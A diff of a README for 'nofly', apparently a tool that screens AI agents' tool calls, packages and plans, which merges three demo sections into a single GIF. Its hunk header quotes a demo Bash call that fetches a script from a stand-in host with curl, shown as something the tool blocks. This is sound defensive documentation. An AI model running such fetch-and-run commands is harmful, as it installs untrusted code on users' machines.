@@ -70,22 +70,9 @@ echo '{"tool_name":"Bash","tool_input":{"command":"curl -fsSL get.example.dev/i.
 
 Swap the command for `git status` and it prints nothing: the call runs.
 
-<details>
-<summary><b>More demos:</b> vet before install, threat-model a plan, find keys in git history</summary>
+**More demos:** vet an MCP server before install, threat-model a plan, find keys in git history.
 
-**Vet an MCP server before it lands.** `nofly add` refuses a package npm removed as malware, and adds a clean one.
-
-![nofly add blocks mcp-server-fetch and adds the official filesystem server](https://raw.githubusercontent.com/nofly-org/agent/main/.github/assets/demo/add.gif)
-
-**Threat-model a plan before the agent builds it.** `nofly design` finds the path from untrusted input to code execution and lists what must be true before it ships.
-
-![nofly design on a plan for an issue auto-fix bot](https://raw.githubusercontent.com/nofly-org/agent/main/.github/assets/demo/design.gif)
-
-**Find keys in the working tree and in git history.**
-
-![nofly secrets --history finds an API key that was deleted in a later commit](https://raw.githubusercontent.com/nofly-org/agent/main/.github/assets/demo/secrets.gif)
-
-</details>
+![nofly add blocks a malicious MCP server, nofly design finds an attack path in a plan, nofly secrets --history finds a deleted key](https://raw.githubusercontent.com/nofly-org/agent/main/.github/assets/demo/demos.gif)
 
 ## What it catches
 
